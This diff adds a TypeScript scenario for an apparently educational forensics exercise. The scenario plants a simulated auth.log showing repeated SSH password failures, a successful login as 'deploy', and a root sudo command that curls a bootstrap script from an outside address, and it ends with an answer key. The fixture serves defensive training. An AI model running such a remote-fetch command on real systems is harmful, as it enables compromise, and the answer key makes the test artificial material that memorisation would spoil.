@@ -1,0 +1,11 @@
+import type { ScenarioDefinition } from "../../contracts/scenario";
+import { base, ensure, put, system } from "./common";
+
+const authLog = `Dec 08 00:01:01 bastion sshd[401]: Accepted publickey for admin from 198.51.100.12 port 43122 ssh2\nDec 08 00:14:08 bastion sshd[510]: Failed password for deploy from 192.0.2.77 port 50811 ssh2\nDec 08 00:14:19 bastion sshd[510]: Failed password for deploy from 192.0.2.77 port 50819 ssh2\nDec 08 00:14:31 bastion sshd[510]: Failed password for deploy from 192.0.2.77 port 50827 ssh2\nDec 08 00:15:02 bastion sshd[510]: Accepted password for deploy from 192.0.2.77 port 50840 ssh2\nDec 08 00:15:03 bastion sshd[510]: pam_unix(sshd:session): session opened for user deploy(uid=1002) by (uid=0)\nDec 08 00:16:14 bastion sudo: deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -fsS http://198.51.100.99/bootstrap.sh\nDec 08 00:16:14 bastion sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1002)\nDec 08 00:20:01 bastion CRON[600]: (root) CMD (test -x /usr/sbin/anacron)\n`;
+export const midnightIntrusionScenario: ScenarioDefinition = {
+  id: "midnight-intrusion", missionId: "broken-systems-03", name: "Midnight Intrusion", description: "Reconstruct a suspicious authentication sequence from a static forensic snapshot.", createUsers: () => {},
+  createFilesystem(users) { const root = base(users); ensure(root, "/home/admin", "admin", "admin", 0o700); ensure(root, "/home/deploy", "deploy", "deploy", 0o700); ensure(root, "/etc/ssh"); put(root, "/var/log/auth.log", authLog, "root", "adm", 0o644); put(root, "/var/log/secure", authLog, "root", "adm", 0o644); put(root, "/var/log/syslog", "Dec 08 00:13:00 bastion systemd[1]: Started Daily cleanup.\nDec 08 00:18:00 bastion systemd[1]: Finished Daily cleanup.\n", "root", "adm", 0o644); put(root, "/etc/ssh/sshd_config", "PermitRootLogin no\nPasswordAuthentication yes\nMaxAuthTries 6\n", "root", "root", 0o644); return root; },
+  createSystem: system,
+  evidencePaths: { "auth.failed_attempts": "failed", "auth.successful_login": "accepted", "auth.suspicious_source": "192.0.2.77", "auth.privilege_escalation": "sudo", "auth.command_execution": "curl", "incident.timeline": "timeline" },
+  answers: { account: "deploy", source: "192.0.2.77" },
+};
